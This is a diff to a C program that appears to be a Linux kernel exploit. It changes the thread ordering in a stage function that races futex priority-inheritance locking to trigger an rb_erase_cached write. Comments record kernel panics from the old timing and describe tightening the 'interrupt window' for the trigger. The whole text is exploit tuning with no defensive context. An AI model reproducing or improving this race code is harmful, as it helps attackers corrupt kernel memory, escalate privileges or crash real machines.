@@ -1407,19 +1407,26 @@ static int run_stage(uint64_t pc, uint64_t right)
 
     if (!waitms(&g_t2_done, T2_TIMEOUT_MS + 3000)) { printf("[!] stage: T2 timeout\n"); stage_cleanup(g_fs); return 2; }
 
-    g_stamp_go = 1; __sync_synchronize();
-    if (!waitms(&g_w_stamped, 3000)) { printf("[!] stage: W did not stamp\n"); stage_cleanup(g_fs); return 2; }
-
     {
         int r = setpriority(PRIO_PROCESS, (id_t)g_tid_hb, -10);
         (void)r;
     }
 
+    /* Fast-release ordering, same as the session/seldel path in main():
+     * raise H_B priority BEFORE the stamp and release H_B immediately after
+     * W reports the stamp, with no printf/mark/ms syscall in between. The old
+     * ordering (stamp -> setpriority -> mark -> ms(30) -> release) widened the
+     * interrupt window on W and panicked at r2 pre-trigger on mode 52. */
+    printf("[+] stage: pre-stamp checks passed; H_B priority raised; releasing immediately after stamp\n");
     mark("pre-trigger");
-    ms(30);   /* let the log writer flush: the marks around the trigger are
-               * the only death-window evidence */
+    g_stamp_go = 1; __sync_synchronize();
+    if (!waitms(&g_w_stamped, 3000)) { printf("[!] stage: W did not stamp\n"); stage_cleanup(g_fs); return 2; }
+    if (g_stamp_ret != -99) {
+        printf("[!] stage: stamp result mismatch ret=%d - not releasing H_B\n", g_stamp_ret);
+        stage_cleanup(g_fs);
+        return 2;
+    }
     g_hb_go = 1; __sync_synchronize();
-    mark("post-go");
     /* H_B blocks in futex_lock_pi(Bf) forever (Bf stays owned by W); the
      * rb_erase_cached write happens synchronously inside that call as soon
      * as H_B is scheduled, well within this window.  Do not join H_B. */
